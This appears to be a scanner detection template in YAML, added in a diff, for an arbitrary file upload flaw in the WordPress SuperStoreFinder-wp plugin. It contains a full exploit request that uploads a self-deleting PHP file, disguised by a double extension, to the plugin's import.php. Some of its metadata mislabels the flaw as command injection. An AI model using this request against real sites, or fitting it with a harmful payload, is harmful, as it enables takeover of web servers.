@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1130
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /wp-content/plugins/superstorefinder-wp/ssf-wp-admin/pages/import.php
+    Headers: 'Content-Type: multipart/form-data; boundary=------WebKitFormBoundarybqvzqvmt'
+    PostData: |-
+      ------WebKitFormBoundarybqvzqvmt
+      Content-Disposition: form-data; name="default_location"; filename="test.csv.php"
+      Content-Type: text/csv
+
+      <?php echo md5(123);unlink(__FILE__);?>
+      ------WebKitFormBoundarybqvzqvmt
+    AdditionalParams: ""
+    Remark: 探测请求：命令注入回显 md5 常量
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: 202cb962ac59075b964b07152d234b70
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - wordpress
+Tags:
+  - upload
+  - command-injection
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: WordPressSuperStoreFinder-wp插件import.php任意文件上传漏洞
+    Description: |-
+      WordPress和WordPress plugin都是WordPress基金会的产品。WordPress是一套使用PHP语言开发的博客平台，该平台支持在PHP和MySQL的服务器上架设个人博客网站。WordPress SuperStoreFinder-wp 是一款内置了精确的地理位置，让客户以最简单的方式路由和到达您的商店网点的插件。WordPress SuperStoreFinder-wp 插件没有正确检查文件上传，攻击者可以将Content-Type标头设置为text/csv，并使用双扩展来绕过现有的检查，攻击者可上传恶意文件获取服务器权限。
+      命令注入回显 md5 常量，响应命中 202cb962ac59075b964b07152d234b70 即判定；只回显常量，无破坏性命令。
+      命令被禁用、输出被吞或接口需鉴权时漏报。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: body="wp-content/plugins/superstorefinder-wp"
+  en:
+    Name: WordPress Remote Code Execution (md5 Echo)
+    Description: |-
+      Command injection echoing an md5 constant; a response containing 202cb962ac59075b964b07152d234b70 confirms it. Only a constant is echoed.
+      Misses when command execution is disabled, output is swallowed, or the endpoint requires authentication.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: WordPress
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
